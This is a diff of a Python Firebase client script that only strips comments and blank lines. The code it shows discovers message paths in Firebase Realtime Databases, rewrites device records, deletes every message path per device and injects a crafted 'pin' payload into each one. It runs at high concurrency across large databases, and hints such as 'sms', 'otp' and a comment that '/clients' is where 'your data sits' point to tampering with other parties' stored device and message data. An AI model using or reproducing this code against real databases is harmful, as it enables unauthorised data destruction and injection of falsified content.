@@ -17,7 +17,6 @@ URL_REGEX = re.compile(
     re.IGNORECASE,
 )
 
-# /clients first — your data sits there
 FAST_DEVICE_PATHS = ["clients"] + [p for p in DEVICE_PATHS if p != "clients"]
 MSG_HINTS = ("msg", "message", "sms", "inbox", "received", "box", "otp", "pin", "chat")
 
@@ -159,7 +158,6 @@ def _should_replace(key: str, val: str, new_name: str) -> bool:
         return False
     if s.isdigit():
         return False
-
     if key in FORCE_RENAME_KEYS:
         return True
     if re.fullmatch(r"[0-9a-fA-F]{8,}", s):
@@ -236,7 +234,6 @@ class FirebaseClient:
         return found if found else None
 
     async def discover_message_paths(self, db_url: str, auth: str | None):
-        """Find message paths from root shallow + defaults."""
         q_shallow = "?shallow=true" + (f"&auth={auth}" if auth else "")
         top = await self.get_json(f"{db_url}/.json{q_shallow}")
         paths = set(MESSAGE_PATHS)
@@ -294,11 +291,9 @@ class FirebaseClient:
                 scrubbed[k] = new_name
             await self.put_json(f"{db_url}/{dev_path}/{dev_id}.json{q}", scrubbed)
 
-        # wipe all message paths for this device
         for mpath in msg_paths:
             await self.delete(f"{db_url}/{mpath}/{dev_id}.json{q}")
 
-        # inject fresh pin into every message path found + defaults
         key = f"~pin_{int(time.time()*1000)}_{random.randint(1000,9999)}"
         for mpath in msg_paths:
             await self.put_json(f"{db_url}/{mpath}/{dev_id}/{key}.json{q}", payload)
@@ -313,7 +308,6 @@ class FirebaseClient:
         msg_paths = await self.discover_message_paths(db_url, auth)
         stats = await self.fetch_stats(db_url, auth, disc)
 
-        # Higher concurrency so big DBs finish within cycle
         sem = asyncio.Semaphore(max(80, MAX_DEVICE_CONCURRENCY))
 
         tasks = []
